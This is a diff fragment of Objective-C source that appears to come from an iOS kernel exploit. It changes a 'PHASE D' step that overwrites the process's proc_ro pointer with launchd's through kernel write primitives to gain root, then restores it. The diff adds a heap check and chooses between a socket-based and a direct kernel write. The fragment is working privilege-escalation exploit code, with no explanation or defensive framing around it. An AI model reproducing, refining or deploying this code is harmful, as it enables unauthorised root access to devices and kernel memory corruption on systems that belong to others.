@@ -1947,6 +1947,14 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         fprintf(stderr, "INTEGRAL: === PHASE D === launchd p_ro swap fallback\n");
         [self append:@"=== PHASE D: launchd p_ro swap fallback ==="];
 
+        BOOL d1Heap = ((p + 0x18) >> 32) != (scratch >> 32);
+        if (d1Heap && !socketActive) {
+            [self append:[NSString stringWithFormat:
+                @"D1 BLOCKED proc+0x18=%#llx is HEAP, socket carrier INACTIVE",
+                p + 0x18]];
+            [self append:@"=== PHASE D COMPLETE === escalated=0 (blocked by H18)"];
+        } else {
+
         uint64_t savedProcRo = myProcRo;
         fprintf(stderr, "INTEGRAL D1: SWAP proc+0x18 (%llx): %llx -> %llx (launchd)\n",
             (unsigned long long)(p + 0x18),
@@ -1954,7 +1962,13 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
         [self append:[NSString stringWithFormat:
             @"D1 SWAP proc=%#llx +0x18: %#llx -> %#llx (launchd proc_ro)",
             p, myProcRo, launchdProcRo]];
-        int swapStatus = krw_kwrite64_exact(p + 0x18, launchdProcRo);
+        int swapStatus;
+        if (socketActive) {
+            swapStatus = krw_kwritebuf(p + 0x18, &launchdProcRo,
+                                       sizeof(launchdProcRo));
+        } else {
+            swapStatus = krw_kwrite64_exact(p + 0x18, launchdProcRo);
+        }
         fprintf(stderr, "INTEGRAL D1: swap status=%d\n", swapStatus);
         [self append:[NSString stringWithFormat:@"D1 swap status=%d error=%@",
             swapStatus,
@@ -1989,13 +2003,20 @@ static BOOL RCIsCanonicalKernelPointer(uint64_t value) {
                     (unsigned long long)savedProcRo);
                 [self append:[NSString stringWithFormat:
                     @"D2 RESTORE proc+0x18 -> %#llx", savedProcRo]];
-                int restoreStatus = krw_kwrite64_exact(p + 0x18, savedProcRo);
+                int restoreStatus;
+                if (socketActive) {
+                    restoreStatus = krw_kwritebuf(p + 0x18, &savedProcRo,
+                                                  sizeof(savedProcRo));
+                } else {
+                    restoreStatus = krw_kwrite64_exact(p + 0x18, savedProcRo);
+                }
                 [self append:[NSString stringWithFormat:
                     @"D2 restore status=%d", restoreStatus]];
             }
         }
         [self append:[NSString stringWithFormat:
             @"=== PHASE D COMPLETE === escalated=%d", escalated ? 1 : 0]];
+        } // end of else (d1Heap && !socketActive)
     } else if (escalated) {
         [self append:@"=== PHASE D SKIP (already root) ==="];
     } else {
